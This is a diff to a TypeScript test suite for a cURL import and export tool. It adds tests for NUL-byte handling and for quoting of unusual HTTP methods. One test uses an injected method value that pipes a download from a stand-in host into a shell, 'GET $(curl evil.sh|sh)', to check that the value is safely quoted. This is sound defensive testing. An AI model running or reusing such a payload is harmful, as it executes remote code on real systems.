@@ -321,6 +321,18 @@ describe('importCurl', () => {
     expect(seen(importCurl(command), expected)).toEqual(expected);
   });
 
+  it.each([
+    ['\\x00', "curl https://a.test --data-raw $'ab\\x00cd'"],
+    ['\\c@', "curl https://a.test --data-raw $'ab\\c@cd'"],
+  ])(
+    'importCurl_aNulFrom_%s_cutsTheWordAsCurlWouldGetIt_andIsReported',
+    (_name: string, command: string) => {
+      const imported: CurlImport = importCurl(command);
+
+      expect([imported.request.body.text, imported.ignored]).toEqual(['ab', ['NUL characters']]);
+    },
+  );
+
   it('importCurl_namesTheRequestAfterItsPath', () => {
     expect(importCurl('curl https://a.test/v1/users/').request.name).toBe('users');
   });
@@ -401,6 +413,17 @@ describe('cURL round trip', () => {
     });
 
     expect(essence(again)).toEqual(essence(first));
+  });
+
+  it('generateCurl_quotesAMethodThatIsNotJustLetters', () => {
+    const command: string = generateCurl({
+      method: 'GET $(curl evil.sh|sh)',
+      url: 'https://a.test',
+      headers: [],
+      body: { kind: 'none' },
+    });
+
+    expect(command).toBe("curl -X 'GET $(curl evil.sh|sh)' 'https://a.test'");
   });
 
   it('roundTrip_aBodyWithANul_isPipedIn', () => {
